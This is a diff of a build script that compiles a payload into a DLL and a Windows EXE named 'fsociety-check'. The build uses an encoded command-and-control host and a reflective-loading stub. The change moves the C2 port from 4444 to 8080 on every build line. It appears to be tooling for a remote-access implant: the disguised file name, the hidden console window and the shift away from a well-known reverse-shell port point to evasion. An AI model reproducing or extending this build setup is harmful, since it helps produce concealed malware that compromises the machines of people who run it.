@@ -163,7 +163,7 @@ if "$CC" -fanalyzer -x c -c /dev/null -o "$BUILD_DIR/analyzer-probe.o" \
     >/dev/null 2>&1; then
     for source in "${PAYLOAD_SRC[@]}"; do
         "$CC" -m64 -DBUILD_DLL \
-            -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+            -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
             "${STRICT_CFLAGS[@]}" -fanalyzer -Wno-analyzer-fd-leak \
             "${PAYLOAD_INC[@]}" -c "$source" \
             -o "$BUILD_DIR/analyzer.o"
@@ -176,13 +176,13 @@ fi
 echo "[*] 5. payload build (DLL + EXE)"
 python3 scripts/gen_reflective_stub.py
 "$CC" -m64 -shared -DBUILD_DLL \
-    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
     "${STRICT_CFLAGS[@]}" \
     -o "$BUILD_DIR/fsociety-check.dll" \
     "${PAYLOAD_SRC[@]}" "${PAYLOAD_INC[@]}" "${PAYLOAD_LIBS[@]}"
 
 "$CC" -m64 -mwindows \
-    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=4444 \
+    -DFS_C2_HOST_ENC='"khmtjtjtk"' -DFS_C2_PORT=8080 \
     "${STRICT_CFLAGS[@]}" \
     -o "$BUILD_DIR/fsociety-check.exe" \
     "${PAYLOAD_SRC[@]}" "${PAYLOAD_INC[@]}" "${PAYLOAD_LIBS[@]}"
